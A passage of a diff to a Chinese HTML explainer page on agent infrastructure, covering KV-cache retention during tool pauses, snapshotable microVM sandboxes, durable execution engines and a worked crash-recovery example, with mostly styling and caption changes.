+  text-decoration:none; color:var(--fg-soft); font-size:14.5px;
+}
+.toc-sheet-list a:hover{background:var(--bg-sunk); color:var(--fg)}
+.toc-sheet-list a.active{background:var(--accent-soft); color:var(--accent); font-weight:600}
+.toc-sheet-list .snum{font-variant-numeric:tabular-nums; font-size:12px; color:var(--fg-dim); width:22px}
+.toc-sheet-list a.active .snum{color:var(--accent)}
+.toc-sheet-list .scheck{margin-left:auto; font-size:12px; color:var(--ok); opacity:0}
+.toc-sheet-list a.done .scheck{opacity:1}
+
+@media (min-width:1300px){
+  .toc-fab, .toc-sheet-mask, .toc-sheet{display:none}
+}
 
 @media print{
-  .theme-btn,.rail{display:none}
-  .wrap{margin:0 auto;max-width:none}
-  body{background:#fff;font-size:12pt}
-  .quiz[open] .ans,.quiz .ans{display:block}
+  .theme-btn,.rail,.top-progress,.toc-fab,.toc-sheet-mask,.toc-sheet,.copy-btn,.quiz-toggle-all{display:none!important}
+  .wrap{margin:0 auto; max-width:none}
+  body{background:#fff; font-size:11.5pt}
+  .quiz .ans{display:block!important}
   section{page-break-inside:avoid}
 }
 </style>
 </head>
 <body>
+
+<div class="top-progress" aria-hidden="true"><div class="top-progress-bar" id="topBar"></div></div>
+
 <div class="wrap">
 
   <header class="top">
-    <div class="kicker">
-      <span class="tag">计算机科学</span>
-      <span class="tag">AI 智能体</span>
-      <span class="tag">系统架构</span>
-      <span>2026-12-01</span>
+    <div class="topbar">
+      <div class="kicker">
+        <a class="crumb-link" href="../index.html">← 计算机科学</a>
+        <span class="tag">AI 智能体</span>
+        <span class="tag">系统架构</span>
+        <span class="sep">·</span>
+        <time datetime="2026-12-01">2026-12-01</time>
+      </div>
+      <button class="theme-btn" id="themeBtn" type="button" title="切换浅色 / 深色主题" aria-label="切换深浅色主题">
+        <span id="themeIcon" style="display:inline-flex"></span>
+        <span id="themeText">主题</span>
+      </button>
     </div>
     <h1>Agent Infra（智能体基础设施）</h1>
     <p class="oneliner">传统云基建假设请求短且无状态，而智能体长周期、常停顿、爱分叉——整套底座都得重做。</p>
@@ -226,9 +516,9 @@ footer a{color:var(--fg-soft)}
     <!-- ① 一句话概括 -->
     <section id="s1">
       <h2><span class="num">01</span>一句话讲清</h2>
-      <p class="sec-goal">目标：30 秒建立最粗的正确认知。</p>
+      <p class="sec-lead">30 秒建立最粗的正确认知：它处在哪一层、替上层智能体扛掉了什么底层麻烦。</p>
       <div class="callout tldr">
-        <span class="lbl">TL;DR</span>
+        <span class="lbl"><svg viewBox="0 0 24 24"><path d="M13 2L3 14h8l-1 8 10-12h-8l1-8z"/></svg>TL;DR</span>
         <p>把智能体真正放到生产环境跑起来，光有模型和外围的提示词、检查脚本（harness）还不够，底下还得有一整套管算力调度、代码隔离、断点续跑和状态回滚的底层系统——这就是 Agent Infra。传统的云服务器和数据库是为“人点一下按钮、一秒内返回结果”设计的；而智能体一跑就是几十分钟、中途频繁停下来等工具或等人、还会同时试几条路再回滚，旧底座一接就会丢进度、烧冤枉钱，甚至被生成的代码搞穿宿主机。</p>
       </div>
       <ul>
@@ -241,10 +531,10 @@ footer a{color:var(--fg-soft)}
     <!-- ② 从问题出发 -->
     <section id="s2">
       <h2><span class="num">02</span>为什么会有它</h2>
-      <p class="sec-goal">目标：先感受到旧云底座接上智能体时的三处爆雷，概念才有落点。</p>
+      <p class="sec-lead">把一个跨小时的修 Bug 智能体直接架在传统 Web 云底座上，三处爆雷会挨个发生。</p>
       <p>假设你上线了一个自动修线上 Bug 的编码智能体。一次常规任务要跑 30 轮：先读 4 万 token 的代码库，调模型思考 2 秒，去终端跑全量测试等 90 秒，试着改一版数据库迁移脚本，最后发请求等值班工程师点“批准合并”——这一等就是 6 小时。</p>
       <p>如果你直接把它架在传统 Web 云底座（默认配置的推理服务 + 普通容器 + 多租户共享数据库）上，三颗雷会挨个炸响：</p>
-      <ol>
+      <ol class="step-list">
         <li><b>等工具的 90 秒里，显存缓存被清空了</b>：传统推理引擎以为这一轮请求已经“结束”，按最近最少使用（LRU）策略把那 4 万 token 的键值缓存（KV cache）踢出显存。测试跑完回来，第 9 轮把前情提要从头重算一遍，首字延迟和算力账单双双翻倍。</li>
         <li><b>试错改库时，把隔壁会话污染了</b>：智能体生成了一条有瑕疵的迁移语句，直接改坏了共享测试库的表结构，顺带让同一时刻跑在库上的另外三个智能体集体报错。</li>
         <li><b>等审批的 6 小时里，进程重启导致前功尽弃</b>：Kubernetes 一次常规节点缩容杀掉了容器，内存里的循环变量全部蒸发。工程师点下“批准”时，前 28 轮烧掉的几美元 token 和跑通的补丁当场清零，只能从第 1 轮重头再来。</li>
@@ -300,7 +590,7 @@ footer a{color:var(--fg-soft)}
 
           <text x="360" y="292" font-size="13" fill="var(--fg-dim)" text-anchor="middle">负载从“阅后即焚的短请求”变成“长周期有副作用的程序”，旧底座的三个前提同时失守</text>
         </svg>
-        <figcaption><b>图 1 · </b>把走走停停、带副作用的长会话硬塞进“阅后即焚”的短请求底座，三处断裂是必然的。</figcaption>
+        <figcaption><span class="fig-num">图 1</span>把走走停停、带副作用的长会话硬塞进“阅后即焚”的短请求底座，三处断裂是必然的。</figcaption>
       </figure>
       <p>问题不出在模型不够聪明，也不出在提示词没写好，而是<b>底下那套基础设施对“什么叫一次请求”的基本假设全错了</b>。</p>
     </section>
@@ -308,11 +598,13 @@ footer a{color:var(--fg-soft)}
     <!-- ③ 直觉类比 -->
     <section id="s3">
       <h2><span class="num">03</span>先建立直觉</h2>
-      <p class="sec-goal">目标：顺着已有的 Harness 视角往外退一步，看清工位与整栋实验楼的分工。</p>
+      <p class="sec-lead">顺着已有的 Harness 视角往外退一步，看清“单人操作工位”与“整栋防爆实验楼”的分工。</p>
       <div class="callout key">
-        <span class="lbl">打个比方</span>
+        <span class="lbl"><svg viewBox="0 0 24 24"><path d="M9 18h6M10 22h4M12 2a7 7 0 0 0-4 12.7c.6.5 1 1.3 1 2.1V18h6v-1.2c0-.8.4-1.6 1-2.1A7 7 0 0 0 12 2z"/></svg>打个比方</span>
         <p>如果说 <a href="../harness-engineering/index.html">Harness 工程</a> 是给单个新人配好一张<b>工位</b>（桌上的操作手册、提交前的自动检查器、受限的工牌），那么 <b>Agent Infra 就是整栋实验大楼的防爆隔间、水电网与物业调度系统</b>。而且这栋楼里住的不是朝九晚五的文员，而是几千个随时做危险化学实验、做一半突然定格发呆半天、还动不动把自己克隆成三份同时试不同配方的研究员。普通写字楼跳一次闸全楼重做；这栋实验楼必须做到：谁定格了就自动断电保鲜，谁炸了炉子绝不波及隔壁隔间，谁要试新配方一秒钟就能复印出一整套一模一样的烧杯。</p>
-        <p><b>这个比方在哪里会失效</b>：现实里大楼的供电局不需要偷看研究员的实验笔记，照样能稳定送电。但在 Agent Infra 里，<b>底层资源调度器被迫向上穿透，去理解上层程序跑到了哪一步</b>。如果显卡调度器不知道智能体此刻停下来是“去调一个 2 秒就回来的搜索接口”还是“彻底结束了对话”，它就无法判断那几 GB 的上下文缓存该留还是该删。传统系统严守的“应用逻辑与底层设施互不感知”，在这里失效了。</p>
+        <div class="limit-split">
+          <b class="tag-limit">类比失效处</b>现实里大楼的供电局不需要偷看研究员的实验笔记，照样能稳定送电。但在 Agent Infra 里，<b>底层资源调度器被迫向上穿透，去理解上层程序跑到了哪一步</b>。如果显卡调度器不知道智能体此刻停下来是“去调一个 2 秒就回来的搜索接口”还是“彻底结束了对话”，它就无法判断那几 GB 的上下文缓存该留还是该删。传统系统严守的“应用逻辑与底层设施互不感知”，在这里失效了。
+        </div>
       </div>
       <figure>
         <svg viewBox="0 0 720 310" role="img" aria-label="三层嵌套结构：最内层是冻结的模型权重，中间层是管单次控制回路的 Harness，最外层是提供有状态调度、微沙箱、持久化重放与双协议底座的 Agent Infra">
@@ -355,19 +647,19 @@ footer a{color:var(--fg-soft)}
 
           <text x="360" y="292" font-size="13" fill="var(--fg-dim)" text-anchor="middle">越往里越关乎单步智力，越往外越关乎上千个会话并发时的故障半径与单位成本</text>
         </svg>
-        <figcaption><b>图 2 · </b>Harness 围着单个模型修控制回路；Agent Infra 在更外圈托住成千上万个回路的状态、隔离与容错。</figcaption>
+        <figcaption><span class="fig-num">图 2</span>Harness 围着单个模型修控制回路；Agent Infra 在更外圈托住成千上万个回路的状态、隔离与容错。</figcaption>
       </figure>
     </section>
 
     <!-- ④ 核心机制 -->
     <section id="s4">
       <h2><span class="num">04</span>它到底怎么运作</h2>
-      <p class="sec-goal">目标：拆开 2025–2026 年收敛出的六层系统原语，看每一层替应用代码接管了什么。</p>
+      <p class="sec-lead">拆开 2025–2026 年收敛出的六层系统原语，看每一层替应用代码接管了什么。</p>
       <h3>准确定义</h3>
       <p><b>Agent Infra（智能体基础设施）</b>是介于底层算力/存储硬件与上层智能体应用（模型 + harness）之间的系统软件栈。它的核心动作只有一件：<b>把原本由应用开发者在业务代码里手搓的“跨轮状态驻留、不可信代码隔离、崩溃断点恢复、数据分叉回滚与跨体通信”，下沉为确定性的系统原语（system primitives）</b>。</p>
 
       <h3>拆成六层看</h3>
-      <ol>
+      <ol class="step-list">
         <li><b>程序感知推理调度（Program-aware Serving）</b>：不再把每次模型调用当成孤立请求。UC Berkeley 等提出的 <b>Autellix / Agentix</b> 把整个智能体运行建模为动态有向无环图（DAG），按程序累计服务时长调度以消除队头阻塞（head-of-line blocking），在同等延迟下将程序吞吐提升 4–15 倍；<b>Continuum</b> 则针对工具调用停顿引入键值缓存生存时间（KV cache TTL），根据重算代价与预期等待时长动态决定显存驻留，在 SWE-bench 等多轮负载上将平均作业完成时间缩短 8 倍以上；工业界还通过 <b>LMCache</b>、<b>Mooncake</b> 将长上下文 KV 分层卸载至 CPU 内存与 NVMe。</li>
         <li><b>可快照微沙箱（Snapshotable Sandboxes）</b>：智能体需要执行任意 Bash、编译代码和操控无头浏览器（如 <b>Browserbase + Stagehand</b>）。底层运行时从共享内核的普通容器转向硬件虚拟化的 <b>Firecracker MicroVM</b>（如 <b>E2B</b>）或拦截系统调用的用户态内核 <b>gVisor</b>（如 <b>Modal</b>），并补齐两个核心原语：<code>pause/resume</code>（等待思考或人工时把内存页与磁盘冻结落盘，零空闲算力开销）与 <code>fork</code>（写时复制克隆平行沙箱试跑多套方案）。同时敏感密钥留在沙箱外的身份代理网关动态签名。</li>
         <li><b>持久化执行编排（Durable Execution）</b>：为跨分钟、跨天任务兜底。以 <b>Temporal</b>、<b>Restate</b> 为代表的事件溯源重放（event sourcing replay）引擎，以及以 <b>DBOS</b> 为代表的数据库事务检查点（transactional checkpointing）框架，会在每步模型或工具调用完成时落盘记录；一旦进程崩溃重启，新进程重放历史日志，直接跳过已完成步骤并注入缓存输出，挂起等人工审批数天也不占用活跃计算进程。</li>
@@ -428,19 +720,19 @@ footer a{color:var(--fg-soft)}
             <text x="686" y="322" text-anchor="end">启动与状态切换耗时（毫秒 → 秒级） →</text>
           </g>
         </svg>
-        <figcaption><b>图 3 · </b>内存快照把微虚拟机从右上角的“重而慢”拉回百毫秒级恢复，兼顾了硬件隔离与多步试错速度。</figcaption>
+        <figcaption><span class="fig-num">图 3</span>内存快照把微虚拟机从右上角的“重而慢”拉回百毫秒级恢复，兼顾了硬件隔离与多步试错速度。</figcaption>
       </figure>
     </section>
 
     <!-- ⑤ 具体例子 -->
     <section id="s5">
       <h2><span class="num">05</span>走一个具体例子</h2>
-      <p class="sec-goal">目标：把 02 节炸雷的那次 30 轮修 Bug 会话放到新底座上重跑一遍，对照每一步的数字变化。</p>
+      <p class="sec-lead">把 02 节炸雷的那次 30 轮修 Bug 会话放到新底座上重跑一遍，对照每一步的数字变化。</p>
       <p>回到 02 节那个跑 30 轮修线上 Bug 的编码智能体。现在把底下换成现代 Agent Infra 组合（<code>Temporal 持久化编排 + KV Cache TTL 推理层 + E2B MicroVM 沙箱 + AgentFS / CoW 数据库分支</code>），看同样的三次意外发生时，系统内部怎么接招：</p>
 
       <figure>
-        <svg viewBox="0 0 619 450" xmlns="http://www.w3.org/2000/svg" role="img" aria-label="时序图：持久化编排器、带 TTL 的推理层与可快照沙箱协同完成跨小时任务与崩溃恢复"><defs/><g font-family="sans-serif" lengthAdjust="spacing"><g class="participant-lifeline" data-qualified-name="Orch" data-entity-uid="part1" id="part1-lifeline" data-source-line="20"><g><title>......</title><rect x="79.156" y="57.594" fill="var(--fg)" fill-opacity="0"/><line x1="82.656" y1="57.594" x2="82.656" y2="269.523" style="stroke:var(--d5);stroke-width:0.5;stroke-dasharray:5,5;"/></g><line x1="82.656" y1="269.523" x2="82.656" y2="310.328" style="stroke:var(--d5);stroke-width:0.5;stroke-dasharray:1,4;"/><g><title>......</title><rect x="79.156" y="310.328" width="8" height="81.266" fill="var(--fg)" fill-opacity="0"/><line x1="82.656" y1="310.328" x2="82.656" y2="391.594" style="stroke:var(--d5);stroke-width:0.5;stroke-dasharray:5,5;"/></g></g><g class="participant-lifeline" data-qualified-name="LLM" data-entity-uid="part2" id="part2-lifeline" data-source-line="21"><g><title>......</title><rect x="393.034" y="57.594" width="8" height="211.93" fill="var(--fg)" fill-opacity="0"/><line x1="396.534" y1="57.594" x2="396.534" y2="269.523" style="stroke:var(--d5);stroke-width:0.5;stroke-dasharray:5,5;"/></g><line x1="396.534" y1="269.523" x2="396.534" y2="310.328" style="stroke:var(--d5);stroke-width:0.5;stroke-dasharray:1,4;"/><g><title>......</title><rect x="393.034" y="310.328" width="8" height="81.266" fill="var(--fg)" fill-opacity="0"/><line x1="396.534" y1="310.328" x2="396.534" y2="391.594" style="stroke:var(--d5);stroke-width:0.5;stroke-dasharray:5,5;"/></g></g><g class="participant-lifeline" data-qualified-name="Box" data-entity-uid="part3" id="part3-lifeline" data-source-line="22"><g><title>......</title><rect x="538.236" y="57.594" width="8" height="211.93" fill="var(--fg)" fill-opacity="0"/><line x1="541.736" y1="57.594" x2="541.736" y2="269.523" style="stroke:var(--d5);stroke-width:0.5;stroke-dasharray:5,5;"/></g><line x1="541.736" y1="269.523" x2="541.736" y2="310.328" style="stroke:var(--d5);stroke-width:0.5;stroke-dasharray:1,4;"/><g><title>......</title><rect x="538.236" y="310.328" width="8" height="81.266" fill="var(--fg)" fill-opacity="0"/><line x1="541.736" y1="310.328" x2="541.736" y2="391.594" style="stroke:var(--d5);stroke-width:0.5;stroke-dasharray:5,5;"/></g></g><g class="participant participant-head" data-qualified-name="Orch" data-entity-uid="part1" id="part1-head" data-source-line="20"><rect x="10" y="10" width="145.312" height="46.594" fill="var(--d1-fill)" style="stroke:var(--d1);stroke-width:0.5;" rx="2.5" ry="2.5"/><text x="40.656" y="29.995" fill="var(--fg)" font-size="14" textLength="84">持久化编排器</text><text x="17" y="46.292" fill="var(--fg)" font-size="14" textLength="131.312">(Temporal / DBOS)</text></g><g class="participant participant-head" data-qualified-name="LLM" data-entity-uid="part2" id="part2-head" data-source-line="21"><rect x="327.932" y="10" width="137.204" height="46.594" fill="var(--d1-fill)" style="stroke:var(--d1);stroke-width:0.5;" rx="2.5" ry="2.5"/><text x="354.535" y="29.995" fill="var(--fg)" font-size="14" textLength="84">有状态推理层</text><text x="334.932" y="46.292" fill="var(--fg)" font-size="14" textLength="123.204">(KV Cache + TTL)</text></g><g class="participant participant-head" data-qualified-name="Box" data-entity-uid="part3" id="part3-head" data-source-line="22"><rect x="475.136" y="10" width="133.198" height="46.594" fill="var(--d1-fill)" style="stroke:var(--d1);stroke-width:0.5;" rx="2.5" ry="2.5"/><text x="499.736" y="29.995" fill="var(--fg)" font-size="14" textLength="84">微虚拟机沙箱</text><text x="482.136" y="46.292" fill="var(--fg)" font-size="14" textLength="119.198">(MicroVM + 快照)</text></g><g class="participant participant-tail" data-qualified-name="Orch" data-entity-uid="part1" id="part1-tail" data-source-line="20"><rect x="10" y="391.594" width="145.312" height="46.594" fill="var(--d1-fill)" style="stroke:var(--d1);stroke-width:0.5;" rx="2.5" ry="2.5"/><text x="40.656" y="411.589" fill="var(--fg)" font-size="14" textLength="84">持久化编排器</text><text x="17" y="427.886" fill="var(--fg)" font-size="14" textLength="131.312">(Temporal / DBOS)</text></g><g class="participant participant-tail" data-qualified-name="LLM" data-entity-uid="part2" id="part2-tail" data-source-line="21"><rect x="327.932" y="391.594" width="137.204" height="46.594" fill="var(--d1-fill)" style="stroke:var(--d1);stroke-width:0.5;" rx="2.5" ry="2.5"/><text x="354.535" y="411.589" fill="var(--fg)" font-size="14" textLength="84">有状态推理层</text><text x="334.932" y="427.886" fill="var(--fg)" font-size="14" textLength="123.204">(KV Cache + TTL)</text></g><g class="participant participant-tail" data-qualified-name="Box" data-entity-uid="part3" id="part3-tail" data-source-line="22"><rect x="475.136" y="391.594" width="133.198" height="46.594" fill="var(--d1-fill)" style="stroke:var(--d1);stroke-width:0.5;" rx="2.5" ry="2.5"/><text x="499.736" y="411.589" fill="var(--fg)" font-size="14" textLength="84">微虚拟机沙箱</text><text x="482.136" y="427.886" fill="var(--fg)" font-size="14" textLength="119.198">(MicroVM + 快照)</text></g><g class="message" data-entity-1="part1" data-entity-2="part2" id="msg1" data-source-line="24"><polygon points="384.534,82.727,394.534,86.727,384.534,90.727,388.534,86.727" fill="var(--d5)" style="stroke:var(--d5);stroke-width:1;stroke-linejoin:miter;stroke-miterlimit:10;"/><line x1="82.656" y1="86.727" x2="390.534" y2="86.727" style="stroke:var(--d5);stroke-width:1;"/><text x="89.656" y="81.661" fill="var(--fg)" font-size="13" textLength="202.071">1. 第 8 轮推理（附带会话上下文）</text></g><g class="message" data-entity-1="part2" data-entity-2="part1" id="msg2" data-source-line="25"><polygon points="93.656,111.859,83.656,115.859,93.656,119.859,89.656,115.859" fill="var(--d5)" style="stroke:var(--d5);stroke-width:1;stroke-linejoin:miter;stroke-miterlimit:10;"/><line x1="87.656" y1="115.859" x2="395.534" y2="115.859" style="stroke:var(--d5);stroke-width:1;stroke-dasharray:2,2;"/><text x="99.656" y="110.793" fill="var(--fg)" font-size="13" textLength="277.298">返回工具调用：pytest（为 KV 设定 90s TTL）</text></g><g class="message" data-entity-1="part1" data-entity-2="part3" id="msg3" data-source-line="26"><polygon points="529.736,140.992,539.736,144.992,529.736,148.992,533.736,144.992" fill="var(--d5)" style="stroke:var(--d5);stroke-width:1;stroke-linejoin:miter;stroke-miterlimit:10;"/><line x1="82.656" y1="144.992" x2="535.736" y2="144.992" style="stroke:var(--d5);stroke-width:1;"/><text x="89.656" y="139.926" fill="var(--fg)" font-size="13" textLength="271.026">2. 执行 pytest（耗时 52s，持久化步骤日志）</text></g><g class="message" data-entity-1="part3" data-entity-2="part1" id="msg4" data-source-line="27"><polygon points="93.656,170.125,83.656,174.125,93.656,178.125,89.656,174.125" fill="var(--d5)" style="stroke:var(--d5);stroke-width:1;stroke-linejoin:miter;stroke-miterlimit:10;"/><line x1="87.656" y1="174.125" x2="540.736" y2="174.125" style="stroke:var(--d5);stroke-width:1;stroke-dasharray:2,2;"/><text x="99.656" y="169.059" fill="var(--fg)" font-size="13" textLength="104">返回单测报错输出</text></g><g class="message" data-entity-1="part1" data-entity-2="part2" id="msg5" data-source-line="28"><polygon points="384.534,199.258,394.534,203.258,384.534,207.258,388.534,203.258" fill="var(--d5)" style="stroke:var(--d5);stroke-width:1;stroke-linejoin:miter;stroke-miterlimit:10;"/><line x1="82.656" y1="203.258" x2="390.534" y2="203.258" style="stroke:var(--d5);stroke-width:1;"/><text x="89.656" y="198.192" fill="var(--fg)" font-size="13" textLength="289.879">3. 第 9 轮推理（TTL 未过期，直接命中显存 KV）</text></g><g class="message" data-entity-1="part2" data-entity-2="part1" id="msg6" data-source-line="29"><polygon points="93.656,228.391,83.656,232.391,93.656,236.391,89.656,232.391" fill="var(--d5)" style="stroke:var(--d5);stroke-width:1;stroke-linejoin:miter;stroke-miterlimit:10;"/><line x1="87.656" y1="232.391" x2="395.534" y2="232.391" style="stroke:var(--d5);stroke-width:1;stroke-dasharray:2,2;"/><text x="99.656" y="227.325" fill="var(--fg)" font-size="13" textLength="187.224">返回请求人工审批（interrupt）</text></g><g class="message" data-entity-1="part1" data-entity-2="part3" id="msg7" data-source-line="30"><polygon points="529.736,257.523,539.736,261.523,529.736,265.523,533.736,261.523" fill="var(--d5)" style="stroke:var(--d5);stroke-width:1;stroke-linejoin:miter;stroke-miterlimit:10;"/><line x1="82.656" y1="261.523" x2="535.736" y2="261.523" style="stroke:var(--d5);stroke-width:1;"/><text x="89.656" y="256.458" fill="var(--fg)" font-size="13" textLength="263.764">4. 冻结内存与磁盘快照（pause，释放算力）</text></g><text x="204.809" y="293.734" fill="var(--fg)" font-size="11" textLength="214.773">等待人工审批 6 小时（期间 Worker 重启）</text><g class="message" data-entity-1="part1" data-entity-2="part1" id="msg8" data-source-line="32"><line x1="82.656" y1="331.461" x2="124.656" y2="331.461" style="stroke:var(--d5);stroke-width:1;"/><line x1="124.656" y1="331.461" x2="124.656" y2="344.461" style="stroke:var(--d5);stroke-width:1;"/><line x1="83.656" y1="344.461" x2="124.656" y2="344.461" style="stroke:var(--d5);stroke-width:1;"/><polygon points="93.656,340.461,83.656,344.461,93.656,348.461,89.656,344.461" fill="var(--d5)" style="stroke:var(--d5);stroke-width:1;stroke-linejoin:miter;stroke-miterlimit:10;"/><text x="89.656" y="326.395" fill="var(--fg)" font-size="13" textLength="295.725">5. 新 Worker 重放日志，跳过 1-4 步（0 次重算）</text></g><g class="message" data-entity-1="part1" data-entity-2="part3" id="msg9" data-source-line="33"><polygon points="529.736,369.594,539.736,373.594,529.736,377.594,533.736,373.594" fill="var(--d5)" style="stroke:var(--d5);stroke-width:1;stroke-linejoin:miter;stroke-miterlimit:10;"/><line x1="82.656" y1="373.594" x2="535.736" y2="373.594" style="stroke:var(--d5);stroke-width:1;"/><text x="89.656" y="368.528" fill="var(--fg)" font-size="13" textLength="260.552">6. 从快照毫秒级唤醒（resume）并执行合并</text></g></g><style>text,tspan{font-family:inherit}foreignObject div,foreignObject span,foreignObject p{color:var(--fg)!important;font-family:inherit!important}.edgeLabel,.edgeLabel rect,.labelBkg{fill:var(--bg-soft)!important;background-color:transparent!important}</style></svg>
-        <figcaption><b>图 4 · </b>推理层靠 TTL 扛住秒级工具停顿，编排器与沙箱靠快照和事件日志扛住小时级挂起与进程崩溃。</figcaption>
+        <svg viewBox="0 0 619 450" xmlns="http://www.w3.org/2000/svg" role="img" aria-label="时序图：持久化编排器、带 TTL 的推理层与可快照沙箱协同完成跨小时任务与崩溃恢复"><defs/><g font-family="sans-serif"><g class="participant-lifeline" data-qualified-name="Orch" data-entity-uid="part1" id="part1-lifeline" data-source-line="24"><g><title>......</title><rect x="79.156" y="57.594" fill="var(--fg)" fill-opacity="0"/><line x1="82.656" y1="57.594" x2="82.656" y2="269.523" style="stroke:var(--d5);stroke-width:1.2;stroke-dasharray:5,5;"/></g><line x1="82.656" y1="269.523" x2="82.656" y2="310.328" style="stroke:var(--d5);stroke-width:1.2;stroke-dasharray:1,4;"/><g><title>......</title><rect x="79.156" y="310.328" width="8" height="81.266" fill="var(--fg)" fill-opacity="0"/><line x1="82.656" y1="310.328" x2="82.656" y2="391.594" style="stroke:var(--d5);stroke-width:1.2;stroke-dasharray:5,5;"/></g></g><g class="participant-lifeline" data-qualified-name="LLM" data-entity-uid="part2" id="part2-lifeline" data-source-line="25"><g><title>......</title><rect x="393.034" y="57.594" width="8" height="211.93" fill="var(--fg)" fill-opacity="0"/><line x1="396.534" y1="57.594" x2="396.534" y2="269.523" style="stroke:var(--d5);stroke-width:1.2;stroke-dasharray:5,5;"/></g><line x1="396.534" y1="269.523" x2="396.534" y2="310.328" style="stroke:var(--d5);stroke-width:1.2;stroke-dasharray:1,4;"/><g><title>......</title><rect x="393.034" y="310.328" width="8" height="81.266" fill="var(--fg)" fill-opacity="0"/><line x1="396.534" y1="310.328" x2="396.534" y2="391.594" style="stroke:var(--d5);stroke-width:1.2;stroke-dasharray:5,5;"/></g></g><g class="participant-lifeline" data-qualified-name="Box" data-entity-uid="part3" id="part3-lifeline" data-source-line="26"><g><title>......</title><rect x="538.236" y="57.594" width="8" height="211.93" fill="var(--fg)" fill-opacity="0"/><line x1="541.736" y1="57.594" x2="541.736" y2="269.523" style="stroke:var(--d5);stroke-width:1.2;stroke-dasharray:5,5;"/></g><line x1="541.736" y1="269.523" x2="541.736" y2="310.328" style="stroke:var(--d5);stroke-width:1.2;stroke-dasharray:1,4;"/><g><title>......</title><rect x="538.236" y="310.328" width="8" height="81.266" fill="var(--fg)" fill-opacity="0"/><line x1="541.736" y1="310.328" x2="541.736" y2="391.594" style="stroke:var(--d5);stroke-width:1.2;stroke-dasharray:5,5;"/></g></g><g class="participant participant-head" data-qualified-name="Orch" data-entity-uid="part1" id="part1-head" data-source-line="24"><rect x="10" y="10" width="145.312" height="46.594" fill="var(--d1-fill)" style="stroke:var(--d1);stroke-width:1.4;" rx="6" ry="6"/><text x="40.656" y="29.995" fill="var(--fg)" font-size="14">持久化编排器</text><text x="17" y="46.292" fill="var(--fg)" font-size="14">(Temporal / DBOS)</text></g><g class="participant participant-head" data-qualified-name="LLM" data-entity-uid="part2" id="part2-head" data-source-line="25"><rect x="327.932" y="10" width="137.204" height="46.594" fill="var(--d1-fill)" style="stroke:var(--d1);stroke-width:1.4;" rx="6" ry="6"/><text x="354.535" y="29.995" fill="var(--fg)" font-size="14">有状态推理层</text><text x="334.932" y="46.292" fill="var(--fg)" font-size="14">(KV Cache + TTL)</text></g><g class="participant participant-head" data-qualified-name="Box" data-entity-uid="part3" id="part3-head" data-source-line="26"><rect x="475.136" y="10" width="133.198" height="46.594" fill="var(--d1-fill)" style="stroke:var(--d1);stroke-width:1.4;" rx="6" ry="6"/><text x="499.736" y="29.995" fill="var(--fg)" font-size="14">微虚拟机沙箱</text><text x="482.136" y="46.292" fill="var(--fg)" font-size="14">(MicroVM + 快照)</text></g><g class="participant participant-tail" data-qualified-name="Orch" data-entity-uid="part1" id="part1-tail" data-source-line="24"><rect x="10" y="391.594" width="145.312" height="46.594" fill="var(--d1-fill)" style="stroke:var(--d1);stroke-width:1.4;" rx="6" ry="6"/><text x="40.656" y="411.589" fill="var(--fg)" font-size="14">持久化编排器</text><text x="17" y="427.886" fill="var(--fg)" font-size="14">(Temporal / DBOS)</text></g><g class="participant participant-tail" data-qualified-name="LLM" data-entity-uid="part2" id="part2-tail" data-source-line="25"><rect x="327.932" y="391.594" width="137.204" height="46.594" fill="var(--d1-fill)" style="stroke:var(--d1);stroke-width:1.4;" rx="6" ry="6"/><text x="354.535" y="411.589" fill="var(--fg)" font-size="14">有状态推理层</text><text x="334.932" y="427.886" fill="var(--fg)" font-size="14">(KV Cache + TTL)</text></g><g class="participant participant-tail" data-qualified-name="Box" data-entity-uid="part3" id="part3-tail" data-source-line="26"><rect x="475.136" y="391.594" width="133.198" height="46.594" fill="var(--d1-fill)" style="stroke:var(--d1);stroke-width:1.4;" rx="6" ry="6"/><text x="499.736" y="411.589" fill="var(--fg)" font-size="14">微虚拟机沙箱</text><text x="482.136" y="427.886" fill="var(--fg)" font-size="14">(MicroVM + 快照)</text></g><g class="message" data-entity-1="part1" data-entity-2="part2" id="msg1" data-source-line="28"><polygon points="384.534,82.727,394.534,86.727,384.534,90.727,388.534,86.727" fill="var(--d5)" style="stroke:var(--d5);stroke-width:1;stroke-linejoin:miter;stroke-miterlimit:10;"/><line x1="82.656" y1="86.727" x2="390.534" y2="86.727" style="stroke:var(--d5);stroke-width:1.3;"/><text x="89.656" y="81.661" fill="var(--fg)" font-size="13">1. 第 8 轮推理（附带会话上下文）</text></g><g class="message" data-entity-1="part2" data-entity-2="part1" id="msg2" data-source-line="29"><polygon points="93.656,111.859,83.656,115.859,93.656,119.859,89.656,115.859" fill="var(--d5)" style="stroke:var(--d5);stroke-width:1;stroke-linejoin:miter;stroke-miterlimit:10;"/><line x1="87.656" y1="115.859" x2="395.534" y2="115.859" style="stroke:var(--d5);stroke-width:1.3;stroke-dasharray:2,2;"/><text x="99.656" y="110.793" fill="var(--fg)" font-size="13">返回工具调用：pytest（为 KV 设定 90s TTL）</text></g><g class="message" data-entity-1="part1" data-entity-2="part3" id="msg3" data-source-line="30"><polygon points="529.736,140.992,539.736,144.992,529.736,148.992,533.736,144.992" fill="var(--d5)" style="stroke:var(--d5);stroke-width:1;stroke-linejoin:miter;stroke-miterlimit:10;"/><line x1="82.656" y1="144.992" x2="535.736" y2="144.992" style="stroke:var(--d5);stroke-width:1.3;"/><text x="89.656" y="139.926" fill="var(--fg)" font-size="13">2. 执行 pytest（耗时 52s，持久化步骤日志）</text></g><g class="message" data-entity-1="part3" data-entity-2="part1" id="msg4" data-source-line="31"><polygon points="93.656,170.125,83.656,174.125,93.656,178.125,89.656,174.125" fill="var(--d5)" style="stroke:var(--d5);stroke-width:1;stroke-linejoin:miter;stroke-miterlimit:10;"/><line x1="87.656" y1="174.125" x2="540.736" y2="174.125" style="stroke:var(--d5);stroke-width:1.3;stroke-dasharray:2,2;"/><text x="99.656" y="169.059" fill="var(--fg)" font-size="13">返回单测报错输出</text></g><g class="message" data-entity-1="part1" data-entity-2="part2" id="msg5" data-source-line="32"><polygon points="384.534,199.258,394.534,203.258,384.534,207.258,388.534,203.258" fill="var(--d5)" style="stroke:var(--d5);stroke-width:1;stroke-linejoin:miter;stroke-miterlimit:10;"/><line x1="82.656" y1="203.258" x2="390.534" y2="203.258" style="stroke:var(--d5);stroke-width:1.3;"/><text x="89.656" y="198.192" fill="var(--fg)" font-size="13">3. 第 9 轮推理（TTL 未过期，直接命中显存 KV）</text></g><g class="message" data-entity-1="part2" data-entity-2="part1" id="msg6" data-source-line="33"><polygon points="93.656,228.391,83.656,232.391,93.656,236.391,89.656,232.391" fill="var(--d5)" 